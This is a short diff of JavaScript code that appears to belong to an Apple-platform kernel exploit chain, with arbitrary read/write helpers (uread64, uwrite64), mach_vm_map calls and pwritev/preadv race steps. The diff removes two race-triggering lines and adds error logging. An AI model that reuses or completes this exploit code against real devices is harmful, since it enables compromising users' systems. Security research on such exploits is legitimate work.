@@ -718,7 +718,6 @@
         LOG("[-] mach_vm_map failed!!!");
         exit(0n);
       }
-      w = pwritev(read_fd, iov, 1n, 0x3f00n);
       if (w == 0xFFFFFFFFFFFFFFFFn) {
         let r = pread(read_fd, buffer, size, 0x3f00n + offset);
         let marker = uread64(buffer);
@@ -766,7 +765,6 @@
         LOG("[-] mach_vm_map failed!!!");
         exit(0n);
       }
-      preadv(write_fd, iov, 1n, 0x3f00n);
     }
     uwrite64(target_object_sync_ptr, 0n);
     return;
@@ -8432,6 +8430,8 @@ finally {
 /******/ })()
 ;
   } catch (error) {
+	  LOG(`Main function resulted with an error: ${error}`);
+	  LOG("stack: " + error.stack);
   } finally {
 	  // Post-Exp done.
 	  // Exiting the process.
